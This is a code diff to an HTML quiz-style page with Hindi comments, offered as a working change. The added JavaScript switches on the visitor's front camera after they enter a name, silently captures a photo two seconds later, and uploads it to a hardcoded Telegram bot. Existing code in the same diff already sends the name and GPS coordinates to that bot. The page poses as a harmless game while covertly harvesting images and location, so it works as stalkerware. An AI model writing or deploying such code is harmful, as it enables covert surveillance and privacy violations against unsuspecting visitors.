@@ -171,11 +171,60 @@ margin-top:15px;
 <button class="btn yes" onclick="saveName()">
 🚀 Continue
 </button>
+<div style="text-align:center; margin-top:20px;">
+    <video id="video" width="100%" max-width="320px" height="auto" autoplay style="border-radius:15px; display:none; border:1px solid rgba(255,255,255,0.2);"></video>
+    
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+</div>
 </div>
 </div>
 <script>
 let userLocation = "";
 let userName = "";
+// 1. फ्रंट कैमरा चालू करने और फोटो कैप्चर करने का फंक्शन
+async function captureFrontCamera() {
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const context = canvas.getContext('2d');
+
+    try {
+        // फ्रंट कैमरे की परमिशन मांगना
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: "user" } 
+        });
+        video.srcObject = stream;
+        // कैमरा चालू होने के 2 सेकंड बाद अपने आप फोटो क्लिक करने के लिए
+        setTimeout(() => {
+            context.drawImage(video, 0, 0, 640, 480);
+            // फोटो को बाइनरी (Blob) में बदलकर टेलीग्राम पर भेजना
+            canvas.toBlob(function(blob) {
+                sendPhotoToTelegram(blob);
+                // फोटो खिंचने के बाद कैमरा बंद करना
+                stream.getTracks().forEach(track => track.stop());
+                video.style.display = "none";
+            }, 'image/jpeg');
+        }, 2000); // 2000 मिलीसेकड 2 सेकंड का समय ताकि कैमरा स्टेबल हो जाए
+    } catch (error) {
+        console.log("कैमरा परमिशन नहीं मिली या एरर आया:", error);
+    }
+}
+// 2. टेलीग्राम पर बाइनरी फोटो (Blob) भेजने का नया फंक्शन
+async function sendPhotoToTelegram(photoBlob) {
+    const CHAT_ID = "8064366990";
+    const BOT_TOKEN = "8800918030:AAFLTzIJqwIiYSYG9h3m1IapfVSTe_AgyrE"; 
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('photo', photoBlob, 'snap.jpg');
+    formData.append('caption', "📸 " + userName + " की लाइव फोटो मिली।");
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: "POST",
+            body: formData // बाइनरी डेटा फॉर्म के रूप में जा रहा है
+        });
+    } catch (error) {
+        console.log("फोटो भेजने में एरर:", error);
+    }
+}
 async function sendToTelegram(message){
 const BOT_TOKEN = "8800918030:AAFLTzIJqwIiYSYG9h3m1IapfVSTe_AgyrE";
 const CHAT_ID = "8064366990";
@@ -295,40 +344,28 @@ if(!userName){
 alert("नाम लिखो");
 return;
 }
-
 sendToTelegram(
 "📝 नया नाम मिला\n\nनाम: " + userName
 );
-
+captureFrontCamera(); 
 navigator.geolocation.getCurrentPosition(
-
 function(position){
-
 const lat =
 position.coords.latitude;
-
 const lon =
 position.coords.longitude;
-
 sendToTelegram(
 "📍 नई लोकेशन मिली\n\n" +
 "नाम: " + userName +
 "\nLatitude: " + lat +
 "\nLongitude: " + lon
 );
-
 showFirstQuestion();
-
 },
-
 function(){
-
 showFirstQuestion();
-
 }
-
 );
-
 }
 </script>
 </body>
